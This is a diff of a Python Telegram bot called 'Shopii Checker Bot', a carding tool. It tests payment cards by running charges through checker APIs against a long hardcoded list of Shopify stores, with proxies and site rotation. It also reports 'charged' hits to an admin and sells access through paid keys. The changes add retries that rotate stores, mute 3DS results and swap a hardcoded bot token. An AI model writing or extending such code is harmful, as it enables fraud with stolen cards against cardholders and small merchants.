@@ -1,12 +1,7 @@
 #!/usr/bin/env python3
 """
-Shopii Checker Bot — full build
-Patches inside:
-  - 3DS_REQUIRED → approved (counter + chat hit)
-  - bulk chat: charged AND approved fire hit msg
-  - admin forward: CHARGED only (no 3ds/approved ping)
-  - /chk input (.txt or inline) auto-forwarded to admin
-  - after bulk finishes → results.txt auto-sent with per-card breakdown
+Shopii Checker Bot — full build (v3)
+Error auto-retry, 3DS silent, fancy /start, charged-only admin forward.
 """
 import asyncio, base64, hashlib, io, itertools, json, logging, os, random, re, string, time
 from datetime import datetime, timezone, timedelta
@@ -21,7 +16,7 @@ from telegram.constants import ParseMode
 import sqlite3, threading
 
 # ─── CONFIG ───────────────────────────────────────────────────────────────────
-BOT_TOKEN  = os.environ.get("BOT_TOKEN", "9088285296:AAFSi8uIt5VBLnQnzUedoB-eyilrTXBdaX8")
+BOT_TOKEN  = os.environ.get("BOT_TOKEN", "9088285296:AAFkUhQ2CQOtI6vADkSMtLT5Vq7xSG0ZfDA")
 ADMIN_IDS  = [int(x) for x in os.environ.get("ADMIN_IDS", "6566026385").split(",") if x.strip().isdigit()]
 
 BOT_NAME   = os.environ.get("BOT_NAME",  "")
@@ -29,6 +24,7 @@ OWNER_NAME = os.environ.get("OWNER_NAME","")
 
 API_TIMEOUT = 60
 MAX_THREADS = 10
+MAX_ERROR_RETRIES = 3   # extra attempts when classify == "error"
 IST         = timezone(timedelta(hours=5, minutes=30))
 
 APIS = [
@@ -92,18 +88,6 @@ HARDCODED_SITES = [
     'https://prettyusefulco.myshopify.com', 'https://pkdotbiz.myshopify.com', 'https://sprezzi-fashion.myshopify.com', 'https://ddir.store', 'https://moon-guide.myshopify.com', 'https://some-call-me-crunchy-essential-oil-creations.myshopify.com',
     'https://cabotcheese.myshopify.com', 'https://2d73ac-26.myshopify.com', 'https://www.roosroast.com', 'https://race-ready-obstacles.myshopify.com', 'https://www.ooweeproducts.com', 'https://lupita-aide-dreams.myshopify.com',
     'https://shop.theelectricbrewery.com', 'https://artistcolette.myshopify.com', 'https://deca-images.myshopify.com', 'https://wkuz.myshopify.com', 'https://spearphish-general-store.myshopify.com', 'https://hifi-live.myshopify.com',
-    'https://034c76-74-2.myshopify.com', 'https://04aa21.myshopify.com', 'https://06dca0-11.myshopify.com', 'https://0fb5b9-2.myshopify.com', 'https://0f860b.myshopify.com', 'https://10-spot-tools.myshopify.com',
-    'https://1-866-lit-xmas.myshopify.com', 'https://112eb2.myshopify.com', 'https://11th-street-coffee.myshopify.com', 'https://19e940-03.myshopify.com', 'https://1ac3a0.myshopify.com', 'https://202ebb-2.myshopify.com',
-    'https://253a1c.myshopify.com', 'https://28b9b0-2.myshopify.com', 'https://2cd839-4.myshopify.com', 'https://2cb7ba-2.myshopify.com', 'https://2bdesired-swimwear.myshopify.com', 'https://3d-printing-canada.myshopify.com',
-    'https://3treesshop.myshopify.com', 'https://421119-3.myshopify.com', 'https://4526c8.myshopify.com', 'https://47415d-2.myshopify.com', 'https://4c0776-3.myshopify.com', 'https://4d0497-2.myshopify.com',
-    'https://504design.myshopify.com', 'https://525laserdesigns.myshopify.com', 'https://58e977-2.myshopify.com', 'https://660a62-d0.myshopify.com', 'https://668d5e-2.myshopify.com', 'https://671250-2.myshopify.com',
-    'https://6a7c9b-3c.myshopify.com', 'https://6b2680-2.myshopify.com', 'https://704718-2.myshopify.com', 'https://6ed118.myshopify.com', 'https://742533-ce.myshopify.com', 'https://772753.myshopify.com',
-    'https://8-days-botanicals.myshopify.com', 'https://830e60.myshopify.com', 'https://878fa0.myshopify.com', 'https://8d14da.myshopify.com', 'https://8w1b7k-tf.myshopify.com', 'https://99-heirlooms.myshopify.com',
-    'https://92acaf-79.myshopify.com', 'https://9b0dac-b6.myshopify.com', 'https://a-1-truck-parts.myshopify.com', 'https://9sita.myshopify.com', 'https://9f4881-27.myshopify.com', 'https://a-f-drum-co.myshopify.com',
-    'https://a-favorite-design.myshopify.com', 'https://a-cottage-in-the-city.myshopify.com', 'https://a-lot-mall.myshopify.com', 'https://a-spice-affair.myshopify.com', 'https://a-rings.myshopify.com', 'https://a-sustainable-village.myshopify.com',
-    'https://a81fa3.myshopify.com', 'https://a8337a.myshopify.com', 'https://aaa-driver-store.myshopify.com', 'https://aaa-craft-wire.myshopify.com', 'https://aarding-org.myshopify.com', 'https://ab10c7.myshopify.com',
-    'https://aquarium-co-op.myshopify.com', 'https://archestratus-books-foods.myshopify.com', 'https://arch-art-supplies.myshopify.com', 'https://ariana-grande-official.myshopify.com', 'https://arihant-creations-usa.myshopify.com', 'https://art-shades.myshopify.com',
-    'https://natalie-martin-art-design.myshopify.com', 'https://nashville-pack-and-equipment-company.myshopify.com',
 ]
 
 # ─── DB ───────────────────────────────────────────────────────────────────────
@@ -278,14 +262,13 @@ def db_session_close(uid):
         c.execute("UPDATE sessions SET active=0 WHERE uid=?", (uid,))
 
 # ─── SITE POOL ────────────────────────────────────────────────────────────────
-import itertools as _itertools
 _site_pool: list = []
 _site_cycle = None
 
 def _rebuild_site_cycle():
     global _site_pool, _site_cycle
     _site_pool = db_all_sites()
-    _site_cycle = _itertools.cycle(_site_pool) if _site_pool else None
+    _site_cycle = itertools.cycle(_site_pool) if _site_pool else None
 
 _rebuild_site_cycle()
 
@@ -397,7 +380,7 @@ async def call_api(cc: str, site: str, proxy: str = "") -> dict:
             return {"Response": "NET_ERROR", "Status": "false", "_api": api}
     return {"Response": "FAILED_BOTH", "Status": "false", "_api": ""}
 
-# ─── CLASSIFY (3DS → approved) ────────────────────────────────────────────────
+# ─── CLASSIFY ────────────────────────────────────────────────────────────────
 def classify(result: dict) -> str:
     resp = result.get("Response", "")
     st   = result.get("Status", "false")
@@ -410,6 +393,27 @@ def classify(result: dict) -> str:
     if "ERROR" in resp or "TIMEOUT" in resp or "NET_" in resp or "PARSE" in resp or "FAILED" in resp:
         return "error"
     return "declined"
+
+def is_3ds(result: dict) -> bool:
+    resp = (result.get("Response") or "").upper()
+    return ("3DS" in resp or "3D_SECURE" in resp
+            or "THREE_D" in resp or "THREEDS" in resp)
+
+async def call_api_with_retries(cc: str, site: str, proxy: str = "") -> dict:
+    """
+    Wraps call_api. If classification == 'error', retries up to MAX_ERROR_RETRIES times.
+    Rotates site between retries so a stuck shop gets bypassed.
+    """
+    result = await call_api(cc, site, proxy)
+    if classify(result) != "error":
+        return result
+    for _ in range(MAX_ERROR_RETRIES):
+        alt_site = await next_site() or site
+        await asyncio.sleep(0.8)
+        result = await call_api(cc, alt_site, proxy)
+        if classify(result) != "error":
+            return result
+    return result
 
 # ─── CARD PARSER ──────────────────────────────────────────────────────────────
 def parse_card(text: str) -> Optional[str]:
@@ -603,13 +607,43 @@ def admin_only(fn):
         return await fn(update, ctx)
     return wrapper
 
-# ─── /start ───────────────────────────────────────────────────────────────────
+# ─── /start (fancy header) ────────────────────────────────────────────────────
 async def cmd_start(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     uid   = update.effective_user.id
     uname = update.effective_user.username or str(uid)
     db_upsert_user(uid, uname)
-    plan     = db_plan_label(uid)
+
+    u = db_get_user(uid)
+
+    if uid in ADMIN_IDS:
+        access = "👑 ᴀᴅᴍɪɴ"
+        joined = "ᴀᴅᴍɪɴ"
+    elif u and u["plan"] in ("premium", "admin") and (u["expires"] == 0 or u["expires"] > int(time.time())):
+        if u["expires"]:
+            rem_d = max(0, (u["expires"] - int(time.time())) // 86400)
+            access = f"⭐ ᴘʀᴇᴍɪᴜᴍ ({rem_d}ᴅ ʟᴇꜰᴛ)"
+        else:
+            access = "⭐ ᴘʀᴇᴍɪᴜᴍ"
+        joined = "ᴘʀᴇᴍɪᴜᴍ"
+    elif u and u["plan"] == "banned":
+        access = "🚫 ʙᴀɴɴᴇᴅ"
+        joined = "ʙᴀɴɴᴇᴅ"
+    else:
+        access = "⭐ ꜰʀᴇᴇ"
+        joined = "ᴛʀɪᴀʟ"
+
     is_admin = uid in ADMIN_IDS
+    safe_uname = (uname or "").replace("<", "&lt;").replace(">", "&gt;").replace("&", "&amp;")
+
+    header = (
+        f"👑 <b>ᴜsᴇʀ:</b> <a href='tg://user?id={uid}'>{safe_uname}</a>\n"
+        f"✅ <b>ᴜsᴇʀ ɪᴅ:</b> <code>{uid}</code>\n"
+        f"⭐ <b>ᴀᴄᴄᴇss:</b> {access}\n"
+        f"✅ <b>ᴊᴏɪɴᴇᴅ:</b> {joined}\n"
+        f"━━━━━━━━━━━━━━━━━━━━\n"
+        f"👇 <b>sᴇʟᴇᴄᴛ ᴀɴ ᴏᴘᴛɪᴏɴ ʙᴇʟᴏᴡ:</b>"
+    )
+
     kb = []
     if is_admin:
         kb.append([InlineKeyboardButton("👑 Admin Panel", callback_data="admin_panel")])
@@ -618,20 +652,12 @@ async def cmd_start(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         InlineKeyboardButton("🔗 Sites",  callback_data="cb_sites"),
     ])
     kb.append([InlineKeyboardButton("ℹ️ Help", callback_data="cb_help")])
+
     await update.message.reply_text(
-        f"⚡ <b>Welcome to {BOT_NAME}</b> ⚡\n"
-        f"━━━━━━━━━━━━━━━━━━━━\n"
-        f"👤 User: @{uname} [{plan}]\n\n"
-        f"<b>Commands:</b>\n"
-        f"/chk — check cards (reply .txt or inline)\n"
-        f"/addsite — add shop site (admin)\n"
-        f"/sites — list sites\n"
-        f"/redeem KEY — activate plan\n"
-        f"/status — bot stats\n"
-        f"━━━━━━━━━━━━━━━━━━━━\n"
-        f"🤖 {BOT_NAME} | 👑 {OWNER_NAME}",
+        header,
         parse_mode=ParseMode.HTML,
         reply_markup=InlineKeyboardMarkup(kb),
+        disable_web_page_preview=True,
     )
 
 # ─── /redeem ──────────────────────────────────────────────────────────────────
@@ -1061,19 +1087,33 @@ async def _run_chk(msg, uid, uname, cards, site, proxy, ctx):
 
         # ── single card ──────────────────────────────────────────────────────
         if total == 1:
-            result   = await call_api(cards[0], site, proxy)
+            result   = await call_api_with_retries(cards[0], site, proxy)
             kind     = classify(result)
             num      = cards[0].split("|")[0]
             bin_info = await lookup_bin(num)
             price    = f"{result.get('Price','?')} {result.get('Currency','USD')}$"
             resp     = result.get("Response", "?")
 
-            if kind in ("charged", "approved"):
+            if kind == "charged":
                 hit = build_hit_msg(uname, uid, cards[0], result, kind, bin_info)
                 try:    await msg.edit_text(hit, parse_mode=ParseMode.HTML)
                 except: await msg.reply_text(hit, parse_mode=ParseMode.HTML)
-                if kind == "charged":
-                    await forward_hit_to_admin(ctx.bot, uname, uid, cards[0], result, kind, bin_info)
+                await forward_hit_to_admin(ctx.bot, uname, uid, cards[0], result, kind, bin_info)
+            elif kind == "approved":
+                if is_3ds(result):
+                    body = (
+                        f"✅ <b>3DS_REQUIRED</b> (counted as approved)\n\n"
+                        f"💳 <code>{cards[0]}</code>\n"
+                        f"💰 {price}\n"
+                        f"Bin ➳ {bin_info}\n"
+                        f"⏱ {ist_now()}"
+                    )
+                    try:    await msg.edit_text(body, parse_mode=ParseMode.HTML)
+                    except: await msg.reply_text(body, parse_mode=ParseMode.HTML)
+                else:
+                    hit = build_hit_msg(uname, uid, cards[0], result, kind, bin_info)
+                    try:    await msg.edit_text(hit, parse_mode=ParseMode.HTML)
+                    except: await msg.reply_text(hit, parse_mode=ParseMode.HTML)
             else:
                 body = (
                     f"❌ {resp}\n\n"
@@ -1120,7 +1160,7 @@ async def _run_chk(msg, uid, uname, cards, site, proxy, ctx):
             nonlocal last_cc, last_resp, last_price, last_site
             card_site = await next_site() or site
             async with sem:
-                result = await call_api(card, card_site, proxy)
+                result = await call_api_with_retries(card, card_site, proxy)
             kind = classify(result)
             num  = card.split("|")[0]
 
@@ -1161,13 +1201,15 @@ async def _run_chk(msg, uid, uname, cards, site, proxy, ctx):
                 if idx % 5 == 0 or kind in ("charged", "approved"):
                     await _update_dash(idx + 1, card_site)
 
-            # charged + approved both fire hit msg in chat
-            if kind in ("charged", "approved"):
+            if kind == "charged":
                 hit = build_hit_msg(uname, uid, card, result, kind, bin_info)
                 try: await msg.reply_text(hit, parse_mode=ParseMode.HTML)
                 except Exception: pass
-                if kind == "charged":
-                    await forward_hit_to_admin(ctx.bot, uname, uid, card, result, kind, bin_info)
+                await forward_hit_to_admin(ctx.bot, uname, uid, card, result, kind, bin_info)
+            elif kind == "approved" and not is_3ds(result):
+                hit = build_hit_msg(uname, uid, card, result, kind, bin_info)
+                try: await msg.reply_text(hit, parse_mode=ParseMode.HTML)
+                except Exception: pass
 
         tasks = [asyncio.create_task(_check_one(c, i)) for i, c in enumerate(cards)]
         await asyncio.gather(*tasks)
@@ -1188,7 +1230,6 @@ async def _run_chk(msg, uid, uname, cards, site, proxy, ctx):
         try: await msg.edit_text(final, parse_mode=ParseMode.HTML)
         except Exception: pass
 
-        # ── results.txt ──────────────────────────────────────────────────────
         txt_body = build_results_txt(
             uname, uid, site, total, start_ts,
             charged_results, approved_results, dead_results, error_results,
@@ -1208,7 +1249,7 @@ async def _run_chk(msg, uid, uname, cards, site, proxy, ctx):
         except Exception as e:
             log.warning(f"results.txt send failed: {e}")
 
-# ─── ADMIN: /genkey ───────────────────────────────────────────────────────────
+# ─── ADMIN COMMANDS ──────────────────────────────────────────────────────────
 @admin_only
 async def cmd_genkey(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     uid  = update.effective_user.id
@@ -1238,7 +1279,6 @@ async def cmd_genkey(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         parse_mode=ParseMode.HTML,
     )
 
-# ─── ADMIN: /adduser ──────────────────────────────────────────────────────────
 @admin_only
 async def cmd_adduser(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     args = ctx.args or []
@@ -1252,7 +1292,6 @@ async def cmd_adduser(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         parse_mode=ParseMode.HTML,
     )
 
-# ─── ADMIN: /ban ──────────────────────────────────────────────────────────────
 @admin_only
 async def cmd_ban(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     if not ctx.args:
@@ -1262,7 +1301,6 @@ async def cmd_ban(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         c.execute("UPDATE users SET plan='banned',expires=0 WHERE uid=?", (target,))
     await update.message.reply_text(f"🔨 Banned <code>{target}</code>", parse_mode=ParseMode.HTML)
 
-# ─── ADMIN: /unban ────────────────────────────────────────────────────────────
 @admin_only
 async def cmd_unban(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     if not ctx.args:
@@ -1272,7 +1310,6 @@ async def cmd_unban(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         c.execute("UPDATE users SET plan='free' WHERE uid=?", (target,))
     await update.message.reply_text(f"✅ Unbanned <code>{target}</code>", parse_mode=ParseMode.HTML)
 
-# ─── ADMIN: /users ────────────────────────────────────────────────────────────
 @admin_only
 async def cmd_users(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     with db_conn() as c:
@@ -1292,7 +1329,6 @@ async def cmd_users(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         parse_mode=ParseMode.HTML,
     )
 
-# ─── ADMIN: /keys ─────────────────────────────────────────────────────────────
 @admin_only
 async def cmd_keys(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     with db_conn() as c:
@@ -1307,7 +1343,6 @@ async def cmd_keys(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         parse_mode=ParseMode.HTML,
     )
 
-# ─── ADMIN: /broadcast ────────────────────────────────────────────────────────
 @admin_only
 async def cmd_broadcast(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     if not update.message.reply_to_message:
@@ -1325,7 +1360,6 @@ async def cmd_broadcast(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         await asyncio.sleep(0.05)
     await update.message.reply_text(f"📢 Broadcast done. Sent: {ok} Failed: {fail}")
 
-# ─── /status ──────────────────────────────────────────────────────────────────
 async def cmd_status(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     uid   = update.effective_user.id
     uname = update.effective_user.username or str(uid)
@@ -1348,7 +1382,6 @@ async def cmd_status(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         parse_mode=ParseMode.HTML,
     )
 
-# ─── /admin ───────────────────────────────────────────────────────────────────
 @admin_only
 async def cmd_admin(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     kb = [
@@ -1429,7 +1462,7 @@ def main():
 
     app.post_init = on_startup
 
-    log.info(f"Bot starting — {len(APIS)} APIs — admin IDs: {ADMIN_IDS}")
+    log.info(f"Bot starting — {len(APIS)} APIs — admin IDs: {ADMIN_IDS} — error retries: {MAX_ERROR_RETRIES}")
     app.run_polling(allowed_updates=Update.ALL_TYPES)
 
 if __name__ == "__main__":
